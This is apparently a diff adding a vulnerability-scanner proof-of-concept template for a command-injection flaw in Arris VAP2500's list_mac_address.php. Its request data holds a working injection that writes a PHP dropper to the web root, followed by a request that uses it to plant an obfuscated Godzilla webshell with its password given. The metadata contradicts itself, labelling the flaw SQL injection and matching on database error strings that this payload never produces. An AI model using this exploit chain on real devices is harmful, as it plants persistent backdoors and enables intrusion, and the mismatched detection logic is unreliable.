@@ -1,0 +1,94 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1555
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /list_mac_address.php
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: |-
+      macaddr=00%3A00%3A44%3A00%3A00%3A00%3Becho+%27%3C%3Fphp+file_put_contents%28%24_POST%5B%22filename%22%5D%2C+%24_POST%5B%22content%22%5D%29%3F%3E%27%3E+%2Fvar%2Fwww%2Ftest.php&action=0&settype=1
+
+      利用此小马写入webshell:
+      POST /test.php HTTP/1.1
+      Host: your-ip
+      Accept-Encoding: gzip
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+      Content-Type: application/x-www-form-urlencoded
+      filename=shell.php&content=%3C%3Fphp+%40session_start%28%29%3B+%40set_time_limit%280%29%3B+%40error_reporting%280%29%3B+function+encode%28%24D%2C%24K%29%7B+for%28%24i%3D0%3B%24i%3Cstrlen%28%24D%29%3B%24i%2B%2B%29+%7B+%24c+%3D+%24K%5B%24i%2B1%2615%5D%3B+%24D%5B%24i%5D+%3D+%24D%5B%24i%5D%5E%24c%3B+%7D+return+%24D%3B+%7D+%24pass%3D%22pass%22%3B+%24payloadName%3D%22payload%22%3B+%24key%3D%223c6e0b8a9c15224a%22%3B+if+%28isset%28%24_POST%5B%24pass%5D%29%29%7B+%24data%3Dencode%28base64_decode%28%24_POST%5B%24pass%5D%29%2C%24key%29%3B+if+%28isset%28%24_SESSION%5B%24payloadName%5D%29%29%7B+%24payload%3Dencode%28%24_SESSION%5B%24payloadName%5D%2C%24key%29%3B+if+%28strpos%28%24payload%2C%22getBasicsInfo%22%29%3D%3D%3Dfalse%29%7B+%24payload%3Dencode%28%24payload%2C%24key%29%3B+%7D+eval%28%24payload%29%3B+echo+substr%28md5%28%24pass.%24key%29%2C0%2C16%29%3B+echo+base64_encode%28encode%28%40run%28%24data%29%2C%24key%29%29%3B+echo+substr%28md5%28%24pass.%24key%29%2C16%29%3B+%7Delse%7B+if+%28strpos%28%24data%2C%22getBasicsInfo%22%29%21%3D%3Dfalse%29%7B+%24_SESSION%5B%24payloadName%5D%3Dencode%28%24data%2C%24key%29%3B%7D%7D%7D%3F%3E
+
+      PS：哥斯拉php 密码: pass 加密器：PHP_XOR_BASE64
+    AdditionalParams: ""
+    Remark: 探测请求：注入向量触发数据库报错
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      XPATH syntax error
+      You have an error in your SQL syntax
+      SQL syntax
+      MySQLSyntaxErrorException
+      com.mysql.jdbc.exceptions
+      MariaDB
+      Unclosed quotation mark
+      quoted string not properly terminated
+      Microsoft OLE DB Provider for SQL Server
+      ODBC SQL Server Driver
+      ORA-01756
+      ORA-00933
+      ORA-00936
+      java.sql.SQLException
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - command-injection
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Arris VAP2500 list_mac_address.php 命令注入漏洞
+    Description: |-
+      body="CACHE-CONTROL" && body="/js/cookiecontrol.js"
+      注入向量触发数据库报错，响应命中任一数据库错误特征即判定；只触发报错。
+      自定义错误页/统一异常处理会漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: body="CACHE-CONTROL" && body="/js/cookiecontrol.js"
+  en:
+    Name: Arris SQL Injection (Error Signature)
+    Description: |-
+      Injects a vector that triggers a database error; any database-error signature in the response confirms it. Error probing only.
+      Misses behind custom error pages or unified exception handling; review after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: Arris
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
